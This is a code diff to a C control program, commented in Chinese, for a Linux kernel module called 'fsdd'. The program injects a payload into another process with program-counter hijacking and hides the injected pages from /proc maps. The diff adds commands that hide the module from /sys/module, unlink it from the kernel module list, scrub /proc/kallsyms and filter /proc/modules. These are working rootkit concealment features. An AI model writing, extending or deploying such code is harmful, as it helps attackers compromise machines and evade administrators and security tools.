@@ -7,8 +7,13 @@
  *
  * 命令（从 stdin 读一行，空格分隔）：
  *   t <pid>     投递 payload 到 pid（含 pc 劫持）
- *   r           读回上一轮 payload 的结果并打开该页的 maps 过滤
+ *   r           读回上一轮 payload 的结果并登记隐藏页
  *   s           打印状态
+ *   x <0|1>     隐藏 / 重建 /sys/module/<name>
+ *   u <0|1>     摘链 / 回链 modules 链表（摘链连带清 /proc/kallsyms）
+ *   o <0|1>     装 / 卸 /proc/modules 行过滤
+ *   p           读 /proc/modules 过滤命中数
+ *   l           读已登记隐藏页组数（low8=cnt high8=dropped）
  *   q           退出（模块留在内核里）
  */
 typedef unsigned long u64;
@@ -228,6 +233,40 @@ int cmain(long *sp)
 		if (cmd[0] == 'm') {
 			rc = sys_ioctl(mfd, 0x460dUL, 0);   /* KSYMHITS */
 			puts_("[fsdd] ksymhits="); putdec(rc); puts_("\n");
+			continue;
+		}
+		if (cmd[0] == 'x') {
+			long on = atoi_(&cmd[2]);
+
+			rc = sys_ioctl(mfd, 0x460fUL, (unsigned long)on);  /* SYSFS */
+			puts_("[fsdd] sysfs hide on="); putdec(on);
+			puts_(" rc="); putdec(rc); puts_("\n");
+			continue;
+		}
+		if (cmd[0] == 'u') {
+			long on = atoi_(&cmd[2]);
+
+			rc = sys_ioctl(mfd, 0x4601UL, (unsigned long)on);  /* HIDE 摘链/回链 */
+			puts_("[fsdd] unlink on="); putdec(on);
+			puts_(" rc="); putdec(rc); puts_("\n");
+			continue;
+		}
+		if (cmd[0] == 'o') {
+			long on = atoi_(&cmd[2]);
+
+			rc = sys_ioctl(mfd, on ? 0x4610UL : 0x4612UL, 0);  /* MODHIDE / MODHOFF */
+			puts_("[fsdd] modhide on="); putdec(on);
+			puts_(" rc="); putdec(rc); puts_("\n");
+			continue;
+		}
+		if (cmd[0] == 'p') {
+			rc = sys_ioctl(mfd, 0x4611UL, 0);                  /* MODHITS */
+			puts_("[fsdd] modhits="); putdec(rc); puts_("\n");
+			continue;
+		}
+		if (cmd[0] == 'l') {
+			rc = sys_ioctl(mfd, 0x4613UL, 0);                  /* HIDEPGS */
+			puts_("[fsdd] hidepgs="); puthex((u64)rc); puts_("\n");
 			continue;
 		}
 		if (cmd[0] == 's') {
